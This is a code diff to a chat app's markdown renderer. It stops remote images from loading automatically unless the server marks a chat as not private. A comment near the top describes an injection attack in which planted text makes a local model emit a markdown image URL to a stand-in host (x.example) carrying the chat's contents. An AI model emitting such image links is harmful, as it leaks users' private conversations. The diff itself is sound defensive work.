@@ -18,6 +18,20 @@ const attr = (s) => s.replace(/"/g, '&quot;').replace(/'/g, '&#39;');
 // tag another pass built, and a url holding a token is not a url.
 const T = '\u0000';
 
+// Remote pictures. `![](https://…)` in her reply makes the BROWSER fetch that
+// address the moment the line is drawn. In a private chat that is a way out
+// with no tool and no gate: a line planted in a document or a memory has a
+// local model write `![](https://x.example/?q=<what the chat said>)`, and the
+// page sends it (Blue hunt T3, 2026-12-08). So a remote picture is drawn only
+// where the SERVER said the chat on screen is not private: the history
+// painter opens it for the rows it paints (chat.js), and every history answer
+// that is not a clear "not private" closes it at once (api.js). Anywhere
+// else (a private chat, or nobody said) it is a line that loads on a click:
+// the address is the person's to send.
+let remoteOk = false;
+export const remoteImages = (ok) => { remoteOk = ok === true; };
+export const remoteAllowed = () => remoteOk;
+
 export const inlineMarkdown = (html) => {
     html = html.replace(/\u0000/g, '');
     const held = [];
@@ -51,7 +65,12 @@ export const inlineMarkdown = (html) => {
     // Balanced parens in URL for Wikipedia etc, tolerates space between ] and (
     html = html.replace(/!\[([^\]]*)\]\s*\(([^()]*(?:\([^)]*\)[^()]*)*)\)/g, (m, alt, url) => {
         url = url.trim().replace(/ /g, '%20');
-        if (/^https?:\/\//i.test(url)) return hold(`<img src="${attr(url)}" alt="${attr(alt)}" class="chat-img" referrerpolicy="no-referrer" loading="lazy">`);
+        if (/^https?:\/\//i.test(url)) {
+            if (remoteOk) return hold(`<img src="${attr(url)}" alt="${attr(alt)}" class="chat-img" referrerpolicy="no-referrer" loading="lazy">`);
+            const host = (url.match(/^https?:\/\/([^\/?#]+)/i) || [])[1] || 'another site';
+            return hold(`<span class="chat-img-pending" role="button" tabindex="0" data-src="${attr(url)}" data-alt="${attr(alt)}" title="${attr(url)}">`
+                        + `\u{1F5BC} picture from ${attr(host)}, not loaded. Click to load it.</span>`);
+        }
         return m;
     });
 
